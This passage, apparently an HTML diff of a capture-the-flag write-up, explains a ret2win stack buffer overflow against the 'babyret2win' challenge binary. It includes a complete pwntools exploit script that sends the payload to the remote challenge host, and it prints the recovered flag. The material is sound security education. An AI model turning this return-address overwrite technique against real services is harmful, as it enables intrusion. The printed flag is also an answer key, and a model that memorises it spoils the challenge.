+<p>I overwrite the return address with <code>win</code>&rsquo;s address (<code>0x4011f6</code>). I also put a <code>ret</code> gadget (<code>0x40101a</code>) before <code>win</code> to keep the stack aligned on 16 bytes. Locally, both versions work, but the extra <code>ret</code> is good practice: some libc functions use <code>movaps</code> instructions that crash if <code>rsp</code> is misaligned at call time.</p>
+<p>The payload looks like this:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">32</span>            <span class="c1"># fill name</span>
+<span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>             <span class="c1"># saved rbp (arbitrary value)</span>
+<span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">ret_gadget</span><span class="p">)</span>    <span class="c1"># optional alignment</span>
+<span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">win</span><span class="p">)</span>           <span class="c1"># return address -&gt; win()</span></code></pre></div>
+<p>Concretely, <code>vuln</code> ends with <code>leave</code> followed by <code>ret</code>. The <code>leave</code> restores <code>rbp</code> and resets <code>rsp</code>, then <code>ret</code> pops the address at <code>rbp+8</code> and jumps to it. Since we replaced that address with <code>win</code>&rsquo;s, execution goes straight into <code>win</code>, which opens <code>flag.txt</code> and writes it to stdout. The extra <code>ret</code> simply pops one more word before entering <code>win</code>, which adjusts the stack alignment.</p>
+<h2 id="en-the-exploit-script">The exploit script</h2>
+<p>The script <code>challenges/warmup/babyret2win/solve.py</code> automates the exploit. It accepts the <code>local</code> argument to run the bundled binary, otherwise it connects to the remote service. The addresses of <code>win</code> and the <code>ret</code> gadget are resolved from the ELF, then the payload is sent after the <code>Name:</code> prompt.</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">os</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>
+
+<span class="n">os</span><span class="o">.</span><span class="n">chdir</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">)))</span>
+<span class="n">HOST</span> <span class="o">=</span> <span class="s2">&quot;warmup-baby-ret2win.challenges.bsides.shellmates.club&quot;</span>
+<span class="n">PORT</span> <span class="o">=</span> <span class="mi">12004</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">local</span> <span class="o">=</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="ow">and</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="o">==</span> <span class="s2">&quot;local&quot;</span>
+    <span class="n">binpath</span> <span class="o">=</span> <span class="s2">&quot;./chall&quot;</span> <span class="k">if</span> <span class="n">local</span> <span class="k">else</span> <span class="kc">None</span>
+    <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s2">&quot;./chall&quot;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+    <span class="n">win</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">symbols</span><span class="p">[</span><span class="s2">&quot;win&quot;</span><span class="p">]</span>
+    <span class="n">ret</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="n">asm</span><span class="p">(</span><span class="s2">&quot;ret&quot;</span><span class="p">)))</span>
+    <span class="k">if</span> <span class="n">local</span><span class="p">:</span>
+        <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s2">&quot;./chall&quot;</span><span class="p">)</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="n">p</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;Name: &quot;</span><span class="p">)</span>
+    <span class="c1"># name[32] (rbp-0x20), saved rbp 8 octets, puis adresse de retour</span>
+    <span class="c1"># ret supplémentaire pour aligner la pile (ABI x86-64) avant win</span>
+    <span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">ret</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">win</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">5</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="n">out</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s2">&quot;replace&quot;</span><span class="p">))</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">rb</span><span class="s2">&quot;shellmates\{[^}]+\}&quot;</span><span class="p">,</span> <span class="n">out</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;FLAG:&quot;</span><span class="p">,</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">())</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<p>When run against the remote service, the script sends 40 bytes of padding followed by the <code>ret</code> gadget and <code>win</code>&rsquo;s address. The expected output is:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Bye.
+shellmates{r3turn_t0_s3nd3r_r3turn_t0_w1n}</code></pre></div>
+<p>The recovered flag is therefore:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{r3turn_t0_s3nd3r_r3turn_t0_w1n}</code></pre></div>
       </div>
 
       <div class="article-end">
